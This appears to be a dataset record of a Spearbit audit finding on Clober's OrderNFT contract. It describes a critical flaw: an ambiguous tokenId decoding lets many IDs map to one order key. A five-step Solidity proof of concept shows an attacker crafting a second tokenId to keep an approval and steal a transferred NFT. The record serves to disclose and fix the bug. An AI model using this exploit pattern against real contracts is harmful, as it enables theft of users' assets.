@@ -1,0 +1,114 @@
+{
+  "assignment": {
+    "category": "business_logic",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "business_logic.missing_validation"
+    ],
+    "subcategory": "missing_validation"
+  },
+  "finding": {
+    "auditfirm_id": "6",
+    "auditfirms_auditfirm": {
+      "logo_square": "spearbit_square.png",
+      "name": "Spearbit"
+    },
+    "bookmarked": false,
+    "content": "## Severity: Critical Risk\n\n## Context\n- OrderNFT.sol#L249-L274 \n- OrderNFT.sol#L70-L74 \n- OrderNFT.sol#L82-L89 \n\n## Description\nThe `encodeId()` function uniquely encodes `OrderKey` to a `uint256` number. However, the `decodeId()` function ambiguously can decode many `tokenId`s to the exact same `OrderKey`. This can be problematic due to the fact that the contract uses `tokenId`s to store approvals. The ambiguity arises from converting `uint8` value to `bool` `isBid` value.\n\n```solidity\nfunction decodeId(uint256 id) public pure returns (CloberOrderBook.OrderKey memory) {\n    uint8 isBid;\n    uint16 priceIndex;\n    uint232 orderIndex;\n    assembly {\n        orderIndex := id\n        priceIndex := shr(232, id)\n        isBid := shr(248, id)\n    }\n    return CloberOrderBook.OrderKey({\n        isBid: isBid == 1, \n        priceIndex: priceIndex, \n        orderIndex: orderIndex\n    });\n}\n```\n\n(Note that the attack is possible only for ASK limit orders.)\n\n## Proof of Concept\n\n1. **Step 1**: Attacker creates an ASK limit order and receives NFT.\n    ```solidity\n    uint16 priceIndex = 100;\n    uint256 orderIndex = orderBook.limitOrder{value: Constants.CLAIM_BOUNTY * 1 gwei}({\n        user: attacker,\n        priceIndex: priceIndex,\n        rawAmount: 0,\n        baseAmount: 10**18,\n        options: _buildLimitOrderOptions(Constants.ASK, Constants.POST_ONLY),\n        data: new bytes(0)\n    });\n    ```\n\n2. **Step 2**: Given the `OrderKey` which represents the created limit order, an attacker can craft ambiguous `tokenIds`.\n    ```solidity\n    CloberOrderBook.OrderKey memory order_key = CloberOrderBook.OrderKey({\n        isBid: false, \n        priceIndex: priceIndex, \n        orderIndex: orderIndex\n    });\n    uint256 tokenId = orderToken.encodeId(order_key);\n    uint256 ambiguous_tokenId = tokenId + (1 << 255); // crafting ambiguous tokenId\n    ```\n\n3. **Step 3**: Attacker approves both victim (can be a third-party protocol like OpenSea) and his other account.\n    ```solidity\n    vm.startPrank(attacker);\n    orderToken.approve(victim, tokenId);\n    orderToken.approve(attacker2, ambiguous_tokenId);\n    vm.stopPrank();\n    ```\n\n4. **Step 4**: Victim transfers the NFT to themselves (or attacker trades it).\n    ```solidity\n    vm.startPrank(victim);\n    orderToken.transferFrom(attacker, victim, tokenId);\n    vm.stopPrank();\n    ```\n\n5. **Step 5**: Attacker steals the NFT.\n    ```solidity\n    vm.startPrank(attacker2);\n    orderToken.transferFrom(victim, attacker2, ambiguous_tokenId);\n    vm.stopPrank();\n    ```\n\n## Recommendation\nValidate the decoded `uint8` value to be either 0 or 1, which unambiguously converts to bid and ask respectively.\n\n## Fixes\n- **Clober**: Fixed in commit `22b9a233`.\n- **Spearbit**: Fixed.",
+    "contest_id": "",
+    "contest_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Clober-Spearbit-Security-Review.pdf",
+    "contest_prize_txt": "",
+    "finders_count": 5,
+    "firm_logo_square": "spearbit_square.png",
+    "firm_name": "Spearbit",
+    "general_score": 5,
+    "github_link": "",
+    "id": "7255",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "Desmond Ho"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Grmpyninja"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Christoph Michel"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Throttle"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Taek Lee"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Validation"
+        }
+      }
+    ],
+    "kind": "PDF",
+    "pdf_link": "https://solodit-bucket.s3.amazonaws.com/storage/reports/spearbit/Clober-Spearbit-Security-Review.pdf",
+    "pdf_page_from": 12,
+    "protocol_id": "39",
+    "protocol_name": "CLOBER",
+    "protocols_protocol": {
+      "name": "CLOBER",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Bridge"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "ordernft-theft-due-to-ambiguous-tokenid-encodingdecoding-scheme-spearbit-clober-pdf",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Clober-Spearbit-Security-Review.pdf",
+    "sponsor_link": "",
+    "sponsor_name": "",
+    "summary": "\nThis bug report is about an issue in the OrderNFT.sol code which is used for encoding and decoding unique ids. The encodeId() function uniquely encodes OrderKey to a uin256 number, however the decodeId() function ambiguously can decode many tokenId's to the exact same OrderKey. This can be problematic because the contract uses tokenId's to store approvals. The ambiguity comes from converting the uint8 value to bool isBid value.\n\nA proof of concept was made to demonstrate the attack, which involves creating an ASK limit order and receiving an NFT, then crafting ambiguous tokenIds using the OrderKey of the order, approving both a victim and the attacker's other account with the tokenIds, then transferring the NFT to the victim, and finally the attacker stealing the NFT.\n\nThe recommendation to fix the issue is to validate the decoded uint8 value to be either 0 or 1, which unambiguously converts to bid and ask respectively. Clober and Spearbit have both fixed the issue in their respective commits.",
+    "title": "OrderNFT theft due to ambiguous tokenId encoding/decoding scheme"
+  }
+}
